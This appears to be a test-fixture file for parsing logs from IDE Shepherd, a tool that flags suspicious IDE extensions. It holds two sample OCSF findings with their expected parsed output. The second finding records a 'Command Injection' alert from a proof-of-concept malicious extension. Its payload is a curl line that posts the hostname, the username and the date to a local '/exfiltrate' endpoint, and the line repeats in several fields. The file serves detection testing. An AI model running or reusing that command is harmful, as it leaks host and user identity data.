@@ -1,0 +1,147 @@
+{
+  "id": "ide-shepherd",
+  "upstream_repo": "DataDog/integrations-core",
+  "upstream_commit": "2627b93a14969f0006156d0c58514ed9950f6bb8",
+  "upstream_path": "ide_shepherd/assets/logs/ide-shepherd_tests.yaml",
+  "license": "BSD-3-Clause",
+  "tests": [
+    {
+      "sample": "{\n  \"isAlert\" : false,\n  \"category_uid\" : 2,\n  \"metadata\" : {\n    \"product\" : {\n      \"name\" : \"IDE Shepherd\",\n      \"vendor_name\" : \"Datadog\"\n    },\n    \"environment\" : {\n      \"ide_version\" : \"1.105.1\",\n      \"ide_flavor\" : \"cursor\"\n    },\n    \"version\" : \"1.6.0\"\n  },\n  \"finding_info\" : {\n    \"uid\" : \"rust-lang.rust-analyzer-0.3.2769-metadata-analysis\",\n    \"title\" : \"Metadata Analysis: rust-lang.rust-analyzer-0.3.2769\",\n    \"desc\" : \"Detected 0 suspicious pattern(s) (Risk: none, Score: 0)\"\n  },\n  \"status_id\" : 1,\n  \"application\" : {\n    \"uid\" : \"rust-lang.rust-analyzer-0.3.2769\",\n    \"path\" : \"/Users/tesnim.hamdouni/.cursor/extensions/rust-lang.rust-analyzer-0.3.2769-darwin-arm64\",\n    \"name\" : \"rust-lang.rust-analyzer\",\n    \"vendor_name\" : \"rust-lang\",\n    \"version\" : \"0.3.2769\"\n  },\n  \"activity_id\" : 2,\n  \"class_uid\" : 2007,\n  \"severity_id\" : 1,\n  \"time\" : 1769418941951,\n  \"type_uid\" : 200702,\n  \"network\" : {\n    \"ip\" : {\n      \"attributes\" : [ {\n        \"ip\" : \"127.0.0.1\",\n        \"source\" : [ \"tags\" ]\n      } ],\n      \"list\" : [ \"127.0.0.1\" ]\n    }\n  }\n}",
+      "expected_custom": {
+        "activity_name": "Update",
+        "class_name": "Application Security Posture Finding",
+        "ide_shepherd": {
+          "activity_name": "Update",
+          "class_name": "Application Security Posture Finding"
+        },
+        "network": {
+          "ip": {
+            "attributes": [
+              {
+                "ip": "127.0.0.1",
+                "source": [
+                  "tags"
+                ]
+              }
+            ],
+            "list": [
+              "127.0.0.1"
+            ]
+          }
+        },
+        "ocsf": {
+          "activity_id": 2,
+          "application": {
+            "name": "rust-lang.rust-analyzer",
+            "path": "/Users/tesnim.hamdouni/.cursor/extensions/rust-lang.rust-analyzer-0.3.2769-darwin-arm64",
+            "uid": "rust-lang.rust-analyzer-0.3.2769",
+            "vendor_name": "rust-lang",
+            "version": "0.3.2769"
+          },
+          "category_uid": 2,
+          "class_uid": 2007,
+          "finding_info": {
+            "desc": "Detected 0 suspicious pattern(s) (Risk: none, Score: 0)",
+            "title": "Metadata Analysis: rust-lang.rust-analyzer-0.3.2769",
+            "uid": "rust-lang.rust-analyzer-0.3.2769-metadata-analysis"
+          },
+          "is_alert": false,
+          "metadata": {
+            "environment": {
+              "ide_flavor": "cursor",
+              "ide_version": "1.105.1"
+            },
+            "product": {
+              "name": "IDE Shepherd",
+              "vendor_name": "Datadog"
+            },
+            "version": "1.6.0"
+          },
+          "severity_id": 1,
+          "status_id": 1,
+          "time": 1769418941951,
+          "type_uid": 200702
+        }
+      },
+      "expected_message": "{\n  \"isAlert\" : false,\n  \"category_uid\" : 2,\n  \"metadata\" : {\n    \"product\" : {\n      \"name\" : \"IDE Shepherd\",\n      \"vendor_name\" : \"Datadog\"\n    },\n    \"environment\" : {\n      \"ide_version\" : \"1.105.1\",\n      \"ide_flavor\" : \"cursor\"\n    },\n    \"version\" : \"1.6.0\"\n  },\n  \"finding_info\" : {\n    \"uid\" : \"rust-lang.rust-analyzer-0.3.2769-metadata-analysis\",\n    \"title\" : \"Metadata Analysis: rust-lang.rust-analyzer-0.3.2769\",\n    \"desc\" : \"Detected 0 suspicious pattern(s) (Risk: none, Score: 0)\"\n  },\n  \"status_id\" : 1,\n  \"application\" : {\n    \"uid\" : \"rust-lang.rust-analyzer-0.3.2769\",\n    \"path\" : \"/Users/tesnim.hamdouni/.cursor/extensions/rust-lang.rust-analyzer-0.3.2769-darwin-arm64\",\n    \"name\" : \"rust-lang.rust-analyzer\",\n    \"vendor_name\" : \"rust-lang\",\n    \"version\" : \"0.3.2769\"\n  },\n  \"activity_id\" : 2,\n  \"class_uid\" : 2007,\n  \"severity_id\" : 1,\n  \"time\" : 1769418941951,\n  \"type_uid\" : 200702,\n  \"network\" : {\n    \"ip\" : {\n      \"attributes\" : [ {\n        \"ip\" : \"127.0.0.1\",\n        \"source\" : [ \"tags\" ]\n      } ],\n      \"list\" : [ \"127.0.0.1\" ]\n    }\n  }\n}",
+      "expected_status": null,
+      "expected_service": null,
+      "expected_timestamp": 1769418941951,
+      "expected_tags": [
+        "source:LOGS_SOURCE"
+      ]
+    },
+    {
+      "sample": "{\n  \"isAlert\" : true,\n  \"category_uid\" : 2,\n  \"metadata\" : {\n    \"product\" : {\n      \"name\" : \"IDE Shepherd\",\n      \"vendor_name\" : \"Datadog\"\n    },\n    \"environment\" : {\n      \"ide_version\" : \"1.107.0\",\n      \"ide_flavor\" : \"vscode\"\n    },\n    \"version\" : \"1.6.0\"\n  },\n  \"resources\" : [ {\n    \"uid\" : \"lotm.mal-xt-poc-99.0.0\",\n    \"role_id\" : 3\n  } ],\n  \"network\" : {\n    \"ip\" : {\n      \"attributes\" : [ {\n        \"ip\" : \"127.0.0.1\",\n        \"source\" : [ \"tags\" ]\n      } ],\n      \"list\" : [ \"127.0.0.1\" ]\n    }\n  },\n  \"observables\" : [ {\n    \"type_id\" : 99,\n    \"name\" : \"Command Injection\",\n    \"value\" : \"curl -X POST -H \\\"Content-Type: application/json\\\" -d \\\"{\\\\\\\"hostname\\\\\\\": \\\\\\\"$(hostname)\\\\\\\", \\\\\\\"username\\\\\\\": \\\\\\\"$(whoami)\\\\\\\", \\\\\\\"timestamp\\\\\\\": \\\\\\\"$(date)\\\\\\\"}\\\" http://localhost:55559/exfiltrate \"\n  } ],\n  \"finding_info\" : {\n    \"uid\" : \"fe018e8b-d950-4a91-9714-0601b8c5c66f\",\n    \"title\" : \"Security Detection: Command Injection\",\n    \"desc\" : \"Detected command injection attempt: curl -X POST -H \\\"Content-Type: application/json\\\" -d \\\"{\\\\\\\"hostname\\\\\\\": \\\\\\\"$(hostname)\\\\\\\", \\\\\\\"username\\\\\\\": \\\\\\\"$(whoami)\\\\\\\", \\\\\\\"timestamp\\\\\\\": \\\\\\\"$(date)\\\\\\\"}\\\" http://localhost:55559/exfiltrate \"\n  },\n  \"status_id\" : 1,\n  \"activity_id\" : 1,\n  \"class_uid\" : 2004,\n  \"severity_id\" : 4,\n  \"time\" : 1768318612012,\n  \"type_uid\" : 200401\n}",
+      "expected_custom": {
+        "activity_name": "Create",
+        "class_name": "Detection Finding",
+        "ide_shepherd": {
+          "activity_name": "Create",
+          "class_name": "Detection Finding"
+        },
+        "network": {
+          "ip": {
+            "attributes": [
+              {
+                "ip": "127.0.0.1",
+                "source": [
+                  "tags"
+                ]
+              }
+            ],
+            "list": [
+              "127.0.0.1"
+            ]
+          }
+        },
+        "ocsf": {
+          "activity_id": 1,
+          "category_uid": 2,
+          "class_uid": 2004,
+          "finding_info": {
+            "desc": "Detected command injection attempt: curl -X POST -H \"Content-Type: application/json\" -d \"{\\\"hostname\\\": \\\"$(hostname)\\\", \\\"username\\\": \\\"$(whoami)\\\", \\\"timestamp\\\": \\\"$(date)\\\"}\" http://localhost:55559/exfiltrate ",
+            "title": "Security Detection: Command Injection",
+            "uid": "fe018e8b-d950-4a91-9714-0601b8c5c66f"
+          },
+          "is_alert": true,
+          "metadata": {
+            "environment": {
+              "ide_flavor": "vscode",
+              "ide_version": "1.107.0"
+            },
+            "product": {
+              "name": "IDE Shepherd",
+              "vendor_name": "Datadog"
+            },
+            "version": "1.6.0"
+          },
+          "observables": [
+            {
+              "name": "Command Injection",
+              "type_id": 99,
+              "value": "curl -X POST -H \"Content-Type: application/json\" -d \"{\\\"hostname\\\": \\\"$(hostname)\\\", \\\"username\\\": \\\"$(whoami)\\\", \\\"timestamp\\\": \\\"$(date)\\\"}\" http://localhost:55559/exfiltrate "
+            }
+          ],
+          "resources": [
+            {
+              "role_id": 3,
+              "uid": "lotm.mal-xt-poc-99.0.0"
+            }
+          ],
+          "severity_id": 4,
+          "status_id": 1,
+          "time": 1768318612012,
+          "type_uid": 200401
+        }
+      },
+      "expected_message": "{\n  \"isAlert\" : true,\n  \"category_uid\" : 2,\n  \"metadata\" : {\n    \"product\" : {\n      \"name\" : \"IDE Shepherd\",\n      \"vendor_name\" : \"Datadog\"\n    },\n    \"environment\" : {\n      \"ide_version\" : \"1.107.0\",\n      \"ide_flavor\" : \"vscode\"\n    },\n    \"version\" : \"1.6.0\"\n  },\n  \"resources\" : [ {\n    \"uid\" : \"lotm.mal-xt-poc-99.0.0\",\n    \"role_id\" : 3\n  } ],\n  \"network\" : {\n    \"ip\" : {\n      \"attributes\" : [ {\n        \"ip\" : \"127.0.0.1\",\n        \"source\" : [ \"tags\" ]\n      } ],\n      \"list\" : [ \"127.0.0.1\" ]\n    }\n  },\n  \"observables\" : [ {\n    \"type_id\" : 99,\n    \"name\" : \"Command Injection\",\n    \"value\" : \"curl -X POST -H \\\"Content-Type: application/json\\\" -d \\\"{\\\\\\\"hostname\\\\\\\": \\\\\\\"$(hostname)\\\\\\\", \\\\\\\"username\\\\\\\": \\\\\\\"$(whoami)\\\\\\\", \\\\\\\"timestamp\\\\\\\": \\\\\\\"$(date)\\\\\\\"}\\\" http://localhost:55559/exfiltrate \"\n  } ],\n  \"finding_info\" : {\n    \"uid\" : \"fe018e8b-d950-4a91-9714-0601b8c5c66f\",\n    \"title\" : \"Security Detection: Command Injection\",\n    \"desc\" : \"Detected command injection attempt: curl -X POST -H \\\"Content-Type: application/json\\\" -d \\\"{\\\\\\\"hostname\\\\\\\": \\\\\\\"$(hostname)\\\\\\\", \\\\\\\"username\\\\\\\": \\\\\\\"$(whoami)\\\\\\\", \\\\\\\"timestamp\\\\\\\": \\\\\\\"$(date)\\\\\\\"}\\\" http://localhost:55559/exfiltrate \"\n  },\n  \"status_id\" : 1,\n  \"activity_id\" : 1,\n  \"class_uid\" : 2004,\n  \"severity_id\" : 4,\n  \"time\" : 1768318612012,\n  \"type_uid\" : 200401\n}",
+      "expected_status": null,
+      "expected_service": null,
+      "expected_timestamp": 1768318612012,
+      "expected_tags": [
+        "source:LOGS_SOURCE"
+      ]
+    }
+  ]
+}
